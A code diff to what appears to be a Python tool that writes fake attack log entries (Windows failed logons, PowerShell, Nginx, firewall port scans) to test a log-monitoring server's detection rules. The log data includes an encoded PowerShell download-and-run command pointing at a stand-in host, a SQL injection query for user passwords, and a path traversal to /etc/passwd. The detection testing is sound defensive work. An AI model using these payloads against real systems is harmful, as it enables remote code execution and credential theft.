@@ -22,7 +22,15 @@ LOGS_DIR = _ROOT / "logs"
 
 def _ensure_log_files() -> None:
     LOGS_DIR.mkdir(parents=True, exist_ok=True)
-    for name in ["auth.log", "syslog.log", "audit.log", "access.log"]:
+    for name in [
+        "auth.log",
+        "syslog.log",
+        "audit.log",
+        "access.log",
+        "nginx_access.log",
+        "ufw.log",
+        "winevent.log",
+    ]:
         f = LOGS_DIR / name
         if not f.exists():
             f.touch()
@@ -114,8 +122,62 @@ def attack_syslog() -> None:
     print("[✓] Đã ghi log hệ thống vào logs/syslog.log -> Server GenericSyslogParser chuẩn hóa dataset: linux.syslog")
 
 
+def attack_win_logon_bruteforce(attacker_ip: str = "203.0.113.88") -> None:
+    now_iso = datetime.now(timezone.utc).strftime("%Y-%m-%dT%H:%M:%S.000000Z")
+    base_rid = int(time.time()) % 100000 + 50000
+    lines = [
+        (
+            '<Event xmlns="http://schemas.microsoft.com/win/2004/08/events/event">'
+            '<System><Provider Name="Microsoft-Windows-Security-Auditing"/><EventID>4625</EventID>'
+            f'<TimeCreated SystemTime="{now_iso}"/><EventRecordID>{base_rid + i}</EventRecordID>'
+            '<Channel>Security</Channel><Computer>WIN-LAB-01</Computer></System>'
+            '<EventData><Data Name="TargetUserName">Administrator</Data><Data Name="LogonType">3</Data>'
+            f'<Data Name="IpAddress">{attacker_ip}</Data><Data Name="IpPort">{54000 + i}</Data>'
+            '<Data Name="SubStatus">0xC000006A</Data></EventData></Event>'
+        )
+        for i in range(6)
+    ]
+    _append_lines(LOGS_DIR / "winevent.log", lines)
+    print(f"[✓] Đã ghi 6 Windows Security Event 4625 từ {attacker_ip} vào logs/winevent.log -> Kích hoạt asp-win-logon-bruteforce (High)")
+
+
+def attack_win_powershell_encoded() -> None:
+    now_iso = datetime.now(timezone.utc).strftime("%Y-%m-%dT%H:%M:%S.000000Z")
+    rid = int(time.time()) % 100000 + 60000
+    line = (
+        '<Event xmlns="http://schemas.microsoft.com/win/2004/08/events/event">'
+        '<System><Provider Name="Microsoft-Windows-PowerShell"/><EventID>4104</EventID>'
+        f'<TimeCreated SystemTime="{now_iso}"/><EventRecordID>{rid}</EventRecordID>'
+        '<Channel>Microsoft-Windows-PowerShell/Operational</Channel><Computer>WIN-LAB-01</Computer></System>'
+        '<EventData><Data Name="ScriptBlockText">powershell.exe -NoP -W Hidden -EncodedCommand SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQAIABOAGUAdAAuAFcAZQBiAEMAbABpAGUAbgB0ACkALgBEAG8AdwBuAGwAbwBhAGQAUwB0AHIAaQBuAGcAKAAnAGgAdAB0AHAAOgAvAC8AZQB2AGkAbAAuAHQAZQBzAHQALwBwAC4AcABzADEAJwApAA==</Data></EventData></Event>'
+    )
+    _append_lines(LOGS_DIR / "winevent.log", [line])
+    print("[✓] Đã ghi Windows PowerShell Event 4104 (-EncodedCommand) vào logs/winevent.log -> Kích hoạt asp-win-suspicious-powershell (Critical)")
+
+
+def attack_nginx_sqli_xss(attacker_ip: str = "198.51.100.66") -> None:
+    now_str = datetime.now().strftime("%d/%b/%Y:%H:%M:%S +0000")
+    lines = [
+        f'{attacker_ip} - - [{now_str}] "GET /api/products?id=1%20UNION%20SELECT%20username,password%20FROM%20users HTTP/1.1" 200 1024 "-" "sqlmap/1.7"',
+        f'{attacker_ip} - - [{now_str}] "GET /download?file=../../../../etc/passwd HTTP/1.1" 403 198 "-" "curl/8.0"',
+    ]
+    _append_lines(LOGS_DIR / "nginx_access.log", lines)
+    print(f"[✓] Đã ghi log Nginx SQLi & LFI từ {attacker_ip} vào logs/nginx_access.log -> Kích hoạt asp-web-sqli-xss-lfi (High)")
+
+
+def attack_ufw_port_scan(attacker_ip: str = "203.0.113.200") -> None:
+    ts = _get_timestamp_syslog()
+    ports = [21, 22, 23, 25, 53, 80, 110, 135, 139, 143, 443, 445, 1433, 3306, 3389, 5432, 8080]
+    lines = [
+        f"{ts} lab-fw kernel: [12345.00{i}] [UFW BLOCK] IN=eth0 OUT= MAC=00 SRC={attacker_ip} DST=10.0.0.15 LEN=44 TOS=0x00 TTL=52 PROTO=TCP SPT={41000 + i} DPT={port} WINDOW=1024 SYN"
+        for i, port in enumerate(ports)
+    ]
+    _append_lines(LOGS_DIR / "ufw.log", lines)
+    print(f"[✓] Đã ghi {len(ports)} sự kiện [UFW BLOCK] quét cổng từ {attacker_ip} vào logs/ufw.log -> Kích hoạt asp-firewall-port-scan (Medium)")
+
+
 def run_all_attacks() -> None:
-    print("\n--- BẮT ĐẦU CHẠY TOÀN BỘ KỊCH BẢN TẤN CÔNG TRÊN WINDOWS CLIENT ---")
+    print("\n--- BẮT ĐẦU CHẠY TOÀN BỘ KỊCH BẢN TẤN CÔNG (LINUX + WINDOWS + NGINX + FIREWALL) ---")
     attack_ssh_bruteforce("203.0.113.77")
     attack_password_spraying("198.51.100.99")
     attack_bruteforce_then_success("192.0.2.15")
@@ -124,7 +186,11 @@ def run_all_attacks() -> None:
     attack_web_scan_404("198.51.100.44")
     attack_audit_logs()
     attack_syslog()
-    print("\n[✓] HOÀN TẤT: 8 kịch bản đã được ghi vào thư mục logs/. Client Agent sẽ đọc và gửi về Server ngay lập tức!\n")
+    attack_win_logon_bruteforce("203.0.113.88")
+    attack_win_powershell_encoded()
+    attack_nginx_sqli_xss("198.51.100.66")
+    attack_ufw_port_scan("203.0.113.200")
+    print("\n[✓] HOÀN TẤT: 12 kịch bản đã được ghi vào thư mục logs/. Client Agent sẽ đọc và gửi về Server ngay lập tức!\n")
 
 
 def show_cheat_sheet() -> None:
@@ -216,7 +282,21 @@ def main() -> int:
     parser = argparse.ArgumentParser(description="ASP Windows Client Attack Tester")
     parser.add_argument(
         "--scenario",
-        choices=["all", "ssh-bruteforce", "password-spraying", "bruteforce-then-success", "sudo-abuse", "sudo-root", "web-scan", "audit", "cheat-sheet"],
+        choices=[
+            "all",
+            "ssh-bruteforce",
+            "password-spraying",
+            "bruteforce-then-success",
+            "sudo-abuse",
+            "sudo-root",
+            "web-scan",
+            "audit",
+            "win-bruteforce",
+            "win-powershell",
+            "nginx-sqli",
+            "ufw-portscan",
+            "cheat-sheet",
+        ],
         help="Run specific attack scenario non-interactively.",
     )
     args = parser.parse_args()
@@ -238,6 +318,14 @@ def main() -> int:
             attack_web_scan_404()
         elif args.scenario == "audit":
             attack_audit_logs()
+        elif args.scenario == "win-bruteforce":
+            attack_win_logon_bruteforce()
+        elif args.scenario == "win-powershell":
+            attack_win_powershell_encoded()
+        elif args.scenario == "nginx-sqli":
+            attack_nginx_sqli_xss()
+        elif args.scenario == "ufw-portscan":
+            attack_ufw_port_scan()
         elif args.scenario == "cheat-sheet":
             show_cheat_sheet()
         return 0
